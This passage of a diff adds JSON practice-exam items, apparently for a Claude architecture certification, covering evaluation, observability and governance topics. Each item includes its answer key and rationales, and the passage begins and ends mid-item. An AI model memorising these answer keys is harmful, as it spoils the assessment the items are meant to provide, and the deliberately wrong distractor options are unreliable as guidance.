+        "Incorrect: Replacing clinical SMEs with ungrounded synthetic labels forfeits domain safety accuracy for medical summaries.",
+        "Incorrect: Labeling 10× more samples against the same vague instructions simply wastes expensive physician time without fixing rubric ambiguity."
+      ],
+      "keyPoints": [
+        "Cohen's kappa",
+        "Rubric calibration",
+        "SME adjudication"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-31",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "intermediate",
+      "domain": "Evaluation, Testing, and Optimization",
+      "topics": [
+        "Pareto optimization",
+        "Model selection",
+        "Benchmarking"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A telecom support org benchmarks four Claude pipelines on 1,500 labeled tickets: (1) `claude-haiku-5-5` (86% acc, 0.9s p95, $0.55/1k), (2) `claude-sonnet-5-6` low effort (93% acc, 1.8s p95, $11/1k), (3) `claude-sonnet-5-6` high effort (94% acc, 4.9s p95, $21/1k), and (4) `claude-opus-5-6` (94.5% acc, 6.2s p95, $24/1k). Business SLAs require ≥92% accuracy and ≤2.5s p95 latency. Which choice is Pareto-optimal?",
+      "options": [
+        "Choose `claude-haiku-5-5` because maximizing low unit cost overrides the mandated 92% minimum customer-accuracy floor",
+        "Choose `claude-opus-5-6` because purchasing the highest headline benchmark accuracy always justifies exceeding latency and cost budgets",
+        "Choose `claude-sonnet-5-6` with low effort because it meets both the ≥92% accuracy and ≤2.5s latency floors at roughly half the cost of high effort",
+        "Choose `claude-sonnet-5-6` with high effort because spending extra thinking tokens guarantees future SLA reductions with no prompt changes"
+      ],
+      "correctIndices": [
+        2
+      ],
+      "concept": "Pareto frontier evaluation maps accuracy, latency, and cost together so architects select the leanest configuration satisfying all business SLA constraints without overpaying for marginal gains.",
+      "missingCheck": "Evaluate every candidate pipeline jointly against hard accuracy and p95 latency floors before choosing solely on best score or lowest price.",
+      "optionRationales": [
+        "Incorrect: Haiku 5.5 delivers 86% accuracy, missing the 92% quality floor (though it could still serve as an upstream triage router).",
+        "Incorrect: Opus 5.6 violates the 2.5s p95 latency SLA at 6.2s and costs more than double Sonnet low effort for only 1.5% extra accuracy.",
+        "Correct: Sonnet 5.6 low effort satisfies both SLA floors (93% ≥ 92%, 1.8s ≤ 2.5s) at the lowest compliant cost ($11/1k tickets).",
+        "Incorrect: High effort misses the 2.5s latency target (4.9s) and nearly doubles cost for only a 1% gain over low effort."
+      ],
+      "keyPoints": [
+        "Pareto frontier",
+        "Multi-objective eval",
+        "SLA floors"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-32",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "intermediate",
+      "domain": "Evaluation, Testing, and Optimization",
+      "topics": [
+        "RAG Triad",
+        "Context precision",
+        "Reranking"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A mortgage-compliance RAG evaluation reports high Context Recall (0.94) and acceptable Faithfulness (0.91), yet very low Context Precision (0.31) alongside degraded Answer Relevance. Inspecting traces shows every query injects 12 chunks where 2 contain exact lending rules and 10 are tangential historical memos that distract Claude. Which optimization targets this bottleneck directly?",
+      "options": [
+        "Double `top_k` from 12 chunks to 24 chunks so the retriever gathers even more historical memos alongside the two relevant policy passages",
+        "Lower generation temperature to 0.0 while leaving all 10 irrelevant historical chunks mixed indiscriminately inside the prompt context window",
+        "Rewrite the model's greeting persona in the system prompt to sound more authoritative while ignoring chunk ranking and relevance scores entirely",
+        "Add a cross-encoder reranker with relevance score thresholding and trim final context to top 3–5 high-signal chunks after hybrid retrieval"
+      ],
+      "correctIndices": [
+        3
+      ],
+      "concept": "High Context Recall paired with low Context Precision means relevant passages are being found but buried in noise; reranking and score thresholding eliminate distractor chunks before generation.",
+      "missingCheck": "Read all RAG Triad metrics together—fixing low Context Precision requires tighter ranking/filtering, not larger top_k or prompt persona tweaks.",
+      "optionRationales": [
+        "Incorrect: Raising `top_k` to 24 floods context with even more irrelevant memos, worsening Context Precision, latency, and attention dilution.",
+        "Incorrect: Zero temperature reduces sampling randomness but cannot prevent distractor memos from swaying which clause Claude cites.",
+        "Incorrect: Authoritative tone masks answer-relevance issues without correcting the noisy retrieved input context.",
+        "Correct: Cross-encoder reranking plus score thresholding retains the 2–4 essential policy chunks while stripping out the distracting historical noise."
+      ],
+      "keyPoints": [
+        "RAG Triad",
+        "Context Precision",
+        "Cross-encoder reranker"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-33",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "advanced",
+      "domain": "Evaluation, Testing, and Optimization",
+      "topics": [
+        "Offline vs online metrics",
+        "Proxy divergence",
+        "Experimentation"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A B2B sales-enablement team optimizes an outbound email drafter until offline rubric scores (tone polish, grammatical clarity, template adherence) climb by 14%. However, a randomized 3-week production A/B test shows zero lift in positive prospect reply rates and slightly lower meeting bookings. What explains this divergence and what should the team do?",
+      "options": [
+        "Proxy metric mismatch: offline rubrics do not predict buyer engagement; recalibrate evals against historic reply-correlated traits and qualitative sales feedback",
+        "A/B test instrumentation bug: assume offline LLM rubric scores are infallible ground truth and force-rollout the new drafter to 100% of sales reps immediately",
+        "Sample bias in live buyers: instruct sales reps to stop sending outbound emails to skeptical prospects until online reply metrics match offline rubric gains",
+        "Context length shortage: switch the drafting prompt to `claude-fable-5-2` at maximum thinking effort without revising what the offline rubric rewards"
+      ],
+      "correctIndices": [
+        0
+      ],
+      "concept": "When offline rubric gains fail to move real business KPIs in randomized online tests, the offline metric is a misaligned proxy (Goodhart's law) and must be recalibrated using real outcome labels.",
+      "missingCheck": "Validate that offline eval scores actually correlate with live business outcomes before optimizing aggressively against automated proxy metrics.",
+      "optionRationales": [
+        "Correct: Re-anchoring offline rubrics to real historical positive-reply patterns and prospect feedback closes the gap between proxy aesthetics and commercial impact.",
+        "Incorrect: Rolling out an unproven variant after a flat 3-week A/B test ignores empirical customer evidence and risks lowering pipeline bookings.",
+        "Incorrect: Cherry-picking responsive prospects corrupts experiment validity and hides why the generated emails underperform broadly.",
+        "Incorrect: Throwing heavier compute at the wrong optimization objective produces more expensive emails still misaligned with buyer behavior."
+      ],
+      "keyPoints": [
+        "Proxy divergence",
+        "Goodhart's law",
+        "Outcome calibration"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-34",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "intermediate",
+      "domain": "Evaluation, Testing, and Optimization",
+      "topics": [
+        "A/B testing",
+        "Statistical power",
+        "Sample size"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A fintech tests a new Claude dispute-resolution prompt expected to nudge self-service resolution from 35.0% baseline to 36.5% (+1.5 percentage points). Product managers want to declare a winner the moment p < 0.05 appears after day 1 (400 sessions). Which experimentation discipline prevents a false positive?",
+      "options": [
+        "Stop the test immediately on day 1 as soon as p < 0.05 appears so the team ships faster and minimizes engineering sprint downtime",
+        "Pre-compute required sample size for 80% statistical power (α = 0.05), run full weekly business cycles, and avoid peeking/early stopping without sequential tests",
+        "Run only the new prompt during Monday mornings and keep the control prompt running during late Friday nights to isolate developer deployment windows",
+        "Split traffic 99% to the new prompt and 1% to control so nearly all customers experience the expected improvement right from hour one"
+      ],
+      "correctIndices": [
+        1
+      ],
+      "concept": "Detecting small conversion lifts (+1.5 pp on 35% baseline) requires tens of thousands of observations per arm, fixed-horizon discipline (or valid sequential testing), and full weekly cycles.",
+      "missingCheck": "Early peeking at p-values on small underpowered samples dramatically inflates false-positive ship decisions in AI A/B tests.",
+      "optionRationales": [
+        "Incorrect: Day-1 peeking with 400 sessions is severely underpowered and produces inflated false-positive rates and winner's curse estimates.",
+        "Correct: Power calculations, fixed sample horizons (or proper sequential methods), and full weekly cycles protect against noise and weekday seasonality.",
+        "Incorrect: Assigning variants by time of day confounds treatment effects completely with customer mix and staffing patterns.",
+        "Incorrect: A 99/1 split starves the control arm of statistical power, making small lift detection practically impossible."
+      ],
+      "keyPoints": [
+        "Statistical power",
+        "No peeking",
+        "Full business cycle"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-35",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "beginner",
+      "domain": "Evaluation, Testing, and Optimization",
+      "topics": [
+        "Eval pyramid",
+        "CI/CD testing",
+        "Mocking tools"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "An insurance engineering team runs a single monolithic end-to-end eval suite hitting live staging databases for every pull request. Runs take 45 minutes, break randomly when staging test data changes, and give vague final-answer pass/fail reports. How should the team restructure its evaluation pipeline?",
+      "options": [
+        "Delete automated tests from pull requests entirely and schedule one manual regression walkthrough across the staging database every quarter",
+        "Duplicate the live staging database onto three extra cloud clusters so the exact same 45-minute end-to-end suite runs sequentially thrice per PR",
+        "Layer an eval pyramid: fast deterministic schema/tool unit tests, mocked-tool trajectory integration tests, and nightly full end-to-end golden runs",
+        "Freeze staging database fixtures forever by revoking database write permissions from every software engineer working on claims microservices"
+      ],
+      "correctIndices": [
+        2
+      ],
+      "concept": "An evaluation pyramid pairs fast deterministic PR unit checks and mocked-tool trajectory tests with deeper nightly end-to-end golden runs to maximize speed, isolation, and diagnostic clarity.",
+      "missingCheck": "Separate flaky external staging data dependencies from deterministic LLM/tool unit and trajectory assertions inside PR CI gates.",
+      "optionRationales": [
+        "Incorrect: Quarterly manual checks let prompt and tool regressions accumulate unnoticed across dozens of weekly production deployments.",
+        "Incorrect: Running the same slow, flaky suite three times multiplies runtime and cloud spend without pinpointing failure causes.",
+        "Correct: Layered evals give engineers rapid, isolated PR feedback on tool calls and schemas while preserving realistic end-to-end nightly coverage.",
+        "Incorrect: Freezing shared staging DBs blocks unrelated engineering teams and fails to isolate prompt-logic regressions cleanly."
+      ],
+      "keyPoints": [
+        "Eval pyramid",
+        "Mocked tool trajectories",
+        "CI feedback speed"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-36",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "advanced",
+      "domain": "Evaluation, Testing, and Optimization",
+      "topics": [
+        "pass^k",
+        "Reliability metrics",
+        "Non-determinism"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "An enterprise IT-remediation agent boasts `pass@1 = 0.80` on a single-trial benchmark, yet operations teams complain that multi-step automated ticket runs fail unpredictably in production. Management asks why 80% success feels so unreliable when every ticket triggers a 5-step sequence requiring zero mistakes. Which reliability metric exposes this compounding risk clearly?",
+      "options": [
+        "Report `pass@5` (at least one success out of five repeated trials) to highlight the agent's best-case potential across retry attempts",
+        "Track `pass^k` (probability all k independent trials succeed) alongside variance histograms so compounding unreliability is visible before rollout",
+        "Average token consumption across successful runs only while excluding timed-out or malformed tool-calling trajectories from monthly KPI dashboards",
+        "Evaluate the agent exclusively at temperature 0.0 on a single benchmark attempt and assume real-world multi-step execution becomes 100% deterministic"
+      ],
+      "correctIndices": [
+        1
+      ],
+      "concept": "While `pass@k` measures best-of-k capability, `pass^k` measures consistency—critical for autonomous enterprise agents where compounding failure rates (e.g., 0.8^5 ≈ 33%) dominate reliability.",
+      "missingCheck": "Do not report single-trial or best-of-k scores to justify unsupervised production agents that must succeed consistently across repeated runs.",
+      "optionRationales": [
+        "Incorrect: `pass@5` rewards occasional lucky successes (nearly 100% even for flaky agents) and hides the exact consistency gap hurting production.",
+        "Correct: `pass^k` exposes compounding failure risk across consecutive runs—showing leadership why an 80% per-step agent succeeds cleanly only ~33% of the time across 5 independent trials.",
+        "Incorrect: Filtering out failed trajectories causes severe survivorship bias and obscures real operational failure rates from leadership.",
+        "Incorrect: Temperature 0.0 reduces sampling variance slightly but does not guarantee deterministic multi-step outcomes against dynamic tool inputs and infrastructure noise."
+      ],
+      "keyPoints": [
+        "pass^k consistency",
+        "Compounding risk",
+        "Variance tracking"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-37",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "advanced",
+      "domain": "Evaluation, Testing, and Optimization",
+      "topics": [
+        "Regression gates",
+        "Model upgrades",
+        "Cost-latency drift"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "An e-commerce dynamic-pricing copilot upgrades to a newer Claude snapshot. Offline accuracy scores stay identical at 94%, so CI approves the release automatically. Two days later, finance alerts that output token spend jumped 62% and p95 latency climbed from 2.1s to 4.9s because the new snapshot emits noticeably longer reasoning traces. Which CI gate prevents this silent regression?",
+      "options": [
+        "Remove offline accuracy benchmarks entirely and promote model snapshot upgrades solely on manual executive impressions of three sample responses",
+        "Disable latency alerting during the first two weeks after every model upgrade so engineering teams avoid investigating expected verbosity shifts",
+        "Add explicit CI release budgets for p95 TTFT, end-to-end latency, average input/output tokens, and projected cost per 1,000 requests alongside quality",
+        "Hard-truncate API `max_tokens` down to 120 tokens globally so the model can never emit verbose responses even when structured JSON gets cut mid-object"
+      ],
+      "correctIndices": [
+        2
+      ],
+      "concept": "Quality-only eval gates miss cost and latency regressions caused by verbosity shifts; production CI gates must track token count, latency percentiles, and unit cost alongside accuracy.",
+      "missingCheck": "Benchmark output-token distributions and p95 latency on every model snapshot upgrade, even when headline accuracy looks unchanged.",
+      "optionRationales": [
+        "Incorrect: Replacing automated benchmarks with three manual impressions loses statistical rigor and catches neither quality nor cost regressions.",
+        "Incorrect: Suppressing latency alerts delays detection of SLA violations and allows runaway token billing to accumulate unchecked.",
+        "Correct: Multi-dimensional CI release budgets catch verbosity-driven spend spikes and latency drift automatically before traffic shifts to production.",
+        "Incorrect: Arbitrarily slashing `max_tokens` clips valid JSON structures and breaks downstream parsing without addressing prompt verbosity cleanly."
+      ],
+      "keyPoints": [
+        "Multi-dimensional CI gate",
+        "Verbosity drift",
+        "Cost-latency budgets"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-38",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "intermediate",
+      "domain": "Evaluation, Testing, and Optimization",
+      "topics": [
+        "Synthetic datasets",
+        "Golden evals",
+        "Human audit"
+      ],
+      "type": "multi",
+      "selectCount": 2,
+      "prompt": "A semiconductor fab is launching a greenfield equipment-SOP Q&A assistant with zero historical user chat logs to build a golden evaluation set. The team plans to generate synthetic test cases using Claude. Which two practices ensure the synthetic eval dataset remains realistic and reliable? (Select two.)",
+      "options": [
+        "Generate all test questions exclusively from the exact same prompt template and model snapshot used in production without human inspection",
+        "Drop negative and unanswerable out-of-scope questions entirely so the golden dataset only measures happy-path retrieval recall scores",
+        "Freeze the synthetic dataset permanently on launch day and never add real production failure cases discovered during live technician queries",
+        "Seed generation from real SOP documents, incident tickets, and SME-identified edge cases covering multi-clause rules and ambiguous phrasing",
+        "Deduplicate near-identical generated items and have domain SMEs audit a stratified sample to remove circular, trivial, or unrealistic QA pairs"
+      ],
+      "correctIndices": [
+        3,
+        4
+      ],
+      "concept": "Effective synthetic eval generation grounds cases in authentic source docs and SME edge-case seeds, then deduplicates and human-audits a stratified sample to prevent circular self-validation.",
+      "missingCheck": "Guard against circular eval bias—unreviewed synthetic questions generated by the same model often reward its own phrasing quirks rather than true correctness.",
+      "optionRationales": [
+        "Incorrect: Using only the production model without human review produces circular, overly clean questions that mask real-world failures.",
+        "Incorrect: Excluding unanswerable out-of-scope queries hides hallucination rates when technicians ask about missing or undocumented tools.",
+        "Incorrect: Evals must continuously fold in real anonymized production misses so the benchmark tracks actual technician usage over time.",
+        "Correct: Grounding synthetic seeds in real SOPs, historical incident logs, and SME edge cases captures realistic fab troubleshooting complexity.",
+        "Correct: Deduplication plus stratified SME auditing weeds out trivial paraphrases, faulty answer keys, and unrealistic user scenarios."
+      ],
+      "keyPoints": [
+        "SME-seeded synthesis",
+        "Stratified human audit",
+        "Out-of-scope coverage"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-39",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "advanced",
+      "domain": "Evaluation, Testing, and Optimization",
+      "topics": [
+        "Error analysis",
+        "Failure taxonomy",
+        "Root-cause triage"
+      ],
+      "type": "multi",
+      "selectCount": 2,
+      "prompt": "An enterprise legal-research assistant fails 18% of complex benchmark queries. Engineers debate whether to switch embedding models, add prompt examples, or raise Adaptive Thinking effort. Which two disciplined error-analysis practices ensure engineering effort targets the highest-leverage fixes? (Select two.)",
+      "options": [
+        "Inspect raw transcripts and tool traces to bucket failures systematically into retrieval miss, reasoning error, tool misuse, or rubric mismatch",
+        "Immediately rewrite five competing prompt paragraphs simultaneously based on whichever single failing screenshot annoyed a stakeholder most recently",
+        "Rank root-cause failure buckets by frequency multiplied by business severity so engineers fix the biggest failure class before micro-tuning edge cases",
+        "Upgrade every pipeline stage blindly to `claude-fable-5-2` before reading any failed trace logs to confirm whether the issue is retrieval or generation",
+        "Delete the 18% failing benchmark queries from the test suite whenever they involve multi-document cross-references to stabilize weekly trend charts"
+      ],
+      "correctIndices": [
+        0,
+        2
+      ],
+      "concept": "Systematic error analysis classifies raw traces into concrete root-cause buckets (retrieval, reasoning, tool, rubric) and prioritizes fixes by weighted frequency × business impact.",
+      "missingCheck": "Never guess prompt edits or model upgrades before inspecting actual failing traces and quantifying how much failure volume each root cause explains.",
+      "optionRationales": [
+        "Correct: Transcript-level root-cause bucketing separates upstream retrieval misses from model reasoning flaws, bad tool calls, or flawed grader rubrics.",
+        "Incorrect: Changing five prompt sections at once confounds attribution and overfits reactively to one noisy anecdote instead of systemic patterns.",
+        "Correct: Prioritizing by frequency × severity directs limited engineering bandwidth toward the failure classes creating the largest legal risk.",
+        "Incorrect: Upgrading the generator model wastes budget when failures actually stem from missing retrieved clauses or broken tool parameters.",
+        "Incorrect: Pruning hard failing queries inflates metrics artificially while shipping real legal-research blind spots to customers."
+      ],
+      "keyPoints": [
+        "Trace bucketing",
+        "Failure taxonomy",
+        "Impact prioritization"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-40",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "advanced",
+      "domain": "Evaluation, Testing, and Optimization",
+      "topics": [
+        "Observability",
+        "OpenTelemetry",
+        "Multi-agent metrics"
+      ],
+      "type": "multi",
+      "selectCount": 3,
+      "prompt": "A global retail supply-chain orchestrator spawns planner, supplier-lookup, and demand-forecast subagents per replenishment request. As traffic grows, intermittent slowness and wrong recommendations emerge. Which three production observability signals are essential to diagnose and govern this multi-agent system? (Select three.)",
+      "options": [
+        "Logging only aggregate daily HTTP 200 OK uptime percentages across the API gateway while discarding per-step subagent traces to minimize storage",
+        "Storing raw unredacted supplier contracts and personal emails inside public dashboard labels so anyone in the company can inspect failures freely",
+        "Distributed trace IDs capturing per-agent latency, input/output/cached tokens, retry counts, and `stop_reason` values across the full execution graph",
+        "Monitoring only Kubernetes host CPU and RAM utilization while omitting LLM token economics, tool error categories, and answer quality signals",
+        "Tool-call success rates, schema-validation error counts, and agent loop-depth/recursion histograms segmented by subagent role and prompt version",
+        "Continuous online groundedness/citation-validity sampling joined with explicit planner override and thumbs-down feedback tied to exact model versions"
+      ],
+      "correctIndices": [
+        2,
+        4,
+        5
+      ],
+      "concept": "Multi-agent production observability links distributed trace spans (latency, tokens, stop_reason), tool/loop reliability histograms, and sampled quality/feedback signals tagged by version.",
+      "missingCheck": "Standard web uptime and CPU dashboards miss silent multi-agent failures like looping planners, malformed tool args, and ungrounded outputs.",
+      "optionRationales": [
+        "Incorrect: Aggregate HTTP 200 percentages conceal multi-agent timeouts, wasted retries, hallucinations, and degraded subagent tool calls.",
+        "Incorrect: Dumping unredacted sensitive records into wide-access dashboards creates severe confidentiality and compliance exposure.",
+        "Correct: End-to-end distributed traces attribute latency spikes, runaway retries, and token costs directly to the specific subagent step responsible.",
+        "Incorrect: Infrastructure CPU/RAM alone tells little about remote LLM inference latency, cache hit rates, or semantic output accuracy.",
+        "Correct: Tool schema error rates and loop-depth histograms expose brittle MCP interfaces and planner oscillation long before full outages occur.",
+        "Correct: Sampled groundedness checks paired with version-tagged human corrections detect silent quality drift across model and prompt releases."
+      ],
+      "keyPoints": [
+        "Distributed tracing",
+        "Tool & loop histograms",
+        "Versioned feedback"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-41",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "beginner",
+      "domain": "Governance, Safety, and Risk Management",
+      "topics": [
+        "SOC 2 Type II",
+        "Change management",
+        "Prompt versioning"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "During a SOC 2 Type II readiness assessment, auditors discover that customer-support managers can edit live production Claude system prompts directly inside an internal web admin form with no pull-request review, version history, or automated regression test. Which remediation establishes auditable change management?",
+      "options": [
+        "Keep the live web editor open to all support managers but ask them verbally to send a brief email recap every Friday summarizing edits they made",
+        "Password-protect the live web editor using one shared team password pasted inside the company wiki so only managers know where to edit prompts",
+        "Restrict editing exclusively to the CTO's personal laptop over SSH while keeping zero version tags, backup copies, or rollback procedures",
+        "Manage prompts as versioned code in Git requiring peer PR review, automated CI eval checks, immutable release tags, and auditable deployment logs"
+      ],
+      "correctIndices": [
+        3
+      ],
+      "concept": "Under SOC 2 change-management controls, production system prompts function as executable logic and must undergo version control, peer review, automated testing, and immutable audit logging.",
+      "missingCheck": "Treat prompt templates and guardrail configs with the same SDLC release controls (Git PR, CI checks, rollback tags) applied to application code.",
+      "optionRationales": [
+        "Incorrect: Friday email recaps are retroactive, unverifiable, and fail to block untested or unauthorized prompt mutations before customer impact.",
+        "Incorrect: Shared passwords eliminate individual attribution, violating core SOC 2 accountability and least-privilege requirements.",
+        "Incorrect: Relying on one executive's laptop creates severe key-person risk and still lacks traceability, testing, and rollback audit trails.",
+        "Correct: Git-backed prompt lifecycle with PR approvals, CI evals, immutable tags, and logged releases directly satisfies SOC 2 change-management expectations."
+      ],
+      "keyPoints": [
+        "SOC 2 change control",
+        "Prompts as code",
+        "Immutable audit trail"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-42",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "intermediate",
+      "domain": "Governance, Safety, and Risk Management",
+      "topics": [
+        "Model Armor",
+        "Google Cloud Vertex AI",
+        "Prompt injection"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A multinational retailer running Claude on Google Cloud Vertex AI wants centralized runtime protection against indirect prompt injection, malicious URLs, and accidental PCI/PII leakage before requests reach Claude and before responses render to shoppers. Which native cloud guardrail layer fits this GCP architecture directly?",
+      "options": [
+        "Google Cloud Model Armor integrated natively with Vertex AI endpoints to screen prompts and responses for injection, unsafe URLs, and sensitive data",
+        "Amazon Bedrock Guardrails invoked cross-cloud over public HTTPS prior to every Vertex AI inference call running inside the GCP retail region",
+        "Client-side JavaScript regex filters executing exclusively inside the shopper's web browser with zero server-side inspection before API dispatch",
+        "A single system-prompt sentence politely reminding Claude to ignore hackers and refrain from echoing any customer credit card digits in responses"
+      ],
+      "correctIndices": [
+        0
+      ],
+      "concept": "Google Cloud Model Armor is the native GCP guardrail layer for Vertex AI, providing prompt-injection defense, malicious-URL scanning, and sensitive-data detection without cross-cloud hops.",
+      "missingCheck": "Match runtime guardrail tooling to the enterprise hosting cloud: Bedrock Guardrails (AWS), Model Armor (GCP), Content Safety (Microsoft Foundry).",
+      "optionRationales": [
+        "Correct: Model Armor runs natively inside GCP alongside Vertex AI, centrally enforcing injection, URL, and PII/PCI protections with unified IAM policies.",
+        "Incorrect: Bouncing GCP shopper traffic cross-cloud through AWS Bedrock Guardrails adds unnecessary latency, egress fees, and multi-cloud auth friction.",
+        "Incorrect: Browser-side JavaScript filters are trivially bypassed by crafting direct API requests and leave server-side PII uninspected.",
+        "Incorrect: Prompt reminders alone are probabilistic and insufficient against determined injection attacks or accidental payment-card leakage."
+      ],
+      "keyPoints": [
+        "Model Armor",
+        "Vertex AI native",
+        "Defense in depth"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-43",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "intermediate",
+      "domain": "Governance, Safety, and Risk Management",
+      "topics": [
+        "Data minimization",
+        "Field projection",
+        "PII protection"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "An internal HR benefits assistant answers simple employee questions such as \"How many vacation days do I have left?\" Developers currently serialize the entire 80-column employee database row—including SSN, bank routing numbers, salary history, and protected medical-leave codes—into Claude's context on every query. Which governance fix addresses this cleanly?",
+      "options": [
+        "Keep serializing all 80 columns unchanged but encrypt the JSON string using Base64 encoding before sending it to Claude's prompt context",
+        "Apply deterministic server-side field allowlisting so only the minimal required fields (e.g., PTO balance, accrual date, tier) enter the prompt context",
+        "Instruct Claude in bold capital letters inside the system prompt never to read, repeat, or remember the SSN and salary columns provided below",
+        "Expand access controls to all company laptops so employees can verify directly whether Claude accidentally leaked another coworker's medical-leave code"
+      ],
+      "correctIndices": [
+        1
+      ],
+      "concept": "Data minimization requires deterministic server-side field projection/allowlisting before inference—sensitive attributes not needed for the task must never enter the LLM context window.",
+      "missingCheck": "Inspect raw assembled prompt payloads in staging to confirm sensitive database columns are stripped out deterministically before any LLM call.",
+      "optionRationales": [
+        "Incorrect: Base64 is reversible obfuscation, not encryption or minimization, and still transmits unnecessary regulated PII to the model provider.",
+        "Correct: Explicit allowlisting keeps SSNs, banking details, and medical codes completely outside the inference boundary while answering PTO questions accurately.",
+        "Incorrect: Passing unneeded secrets and asking the model not to mention them fails prompt-injection tests and violates privacy-by-design principles.",
+        "Incorrect: Widening internal visibility amplifies breach impact rather than restricting unnecessary sensitive-field exposure."
+      ],
+      "keyPoints": [
+        "Data minimization",
+        "Field allowlisting",
+        "Privacy by design"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-44",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "advanced",
+      "domain": "Governance, Safety, and Risk Management",
+      "topics": [
+        "Vendor risk",
+        "Subprocessors",
+        "DPA"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A pharmaceutical enterprise evaluates a third-party SaaS literature-review app powered by Claude. Architecture discovery reveals the SaaS vendor secretly routes uploaded proprietary trial PDFs through an external OCR API, a separate embedding startup, and a third-party LLM observability logger. What vendor-risk step must happen before approval?",
+      "options": [
+        "Accept the SaaS vendor's primary Master Services Agreement alone and assume downstream startups automatically inherit identical retention protections",
+        "Disable HTTPS certificate pinning between the SaaS app and its OCR vendor so internal pharma firewalls can monitor uploaded PDF text directly",
+        "Require full subprocessor inventory disclosure, executed DPAs, ZDR/non-training guarantees, and regional residency verification across every pipeline hop",
+        "Ask the pharma research team to sign a brief internal waiver agreeing not to blame IT security if confidential drug-trial PDFs appear in vendor training sets"
+      ],
+      "correctIndices": [
+        2
+      ],
+      "concept": "End-to-end AI vendor risk management covers the entire subprocessor chain (OCR, embeddings, vector DB, LLM, observability), verifying DPAs, ZDR/no-training terms, and residency at every hop.",
+      "missingCheck": "Trace data flows beyond the primary LLM endpoint—secondary OCR, embedding, and logging vendors often have weaker retention or residency terms.",
+      "optionRationales": [
+        "Incorrect: Downstream subprocessors do not automatically inherit primary cloud guarantees unless bound contractually and verified technically.",
+        "Incorrect: Breaking HTTPS transport security introduces severe man-in-the-middle exposure without fixing vendor data-governance terms.",
+        "Correct: Full subprocessor mapping with DPAs, ZDR/non-training attestations, and residency checks protects proprietary pharma IP across every hop.",
+        "Incorrect: Internal employee waivers cannot negate regulatory obligations or mitigate third-party IP leakage across external vendors."
+      ],
+      "keyPoints": [
+        "Subprocessor chain",
+        "DPA & ZDR",
+        "End-to-end data flow"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-45",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "beginner",
+      "domain": "Governance, Safety, and Risk Management",
+      "topics": [
+        "Transparency",
+        "AI disclosure",
+        "Consumer trust"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A consumer retail bank launches a Claude-powered chat assistant handling card replacements and dispute intake. Product designers propose giving it a realistic human name, photo avatar, and casual typing delays so customers assume they are chatting with a live banker. Which governance policy should the architect require?",
+      "options": [
+        "Approve the human photo and simulated typing delays because higher customer perception of humanity boosts average session satisfaction scores",
+        "Remove human escalation options completely during business hours so customers gradually become accustomed to relying strictly on automated replies",
+        "Wait until a customer explicitly asks 'Are you a bot?' three consecutive times before revealing that an AI system is generating the responses",
+        "Provide clear upfront AI disclosure at session start, avoid deceptive human persona impersonation, and offer frictionless escalation to a live banker"
+      ],
+      "correctIndices": [
+        3
+      ],
+      "concept": "Responsible enterprise AI deployment demands transparent upfront disclosure, non-deceptive identity framing, and accessible escalation to human representatives—aligned with EU AI Act and consumer-protection expectations.",
+      "missingCheck": "Verify customer-facing chatbots never impersonate humans through deceptive avatars, fake typing delays, or hidden escalation paths.",
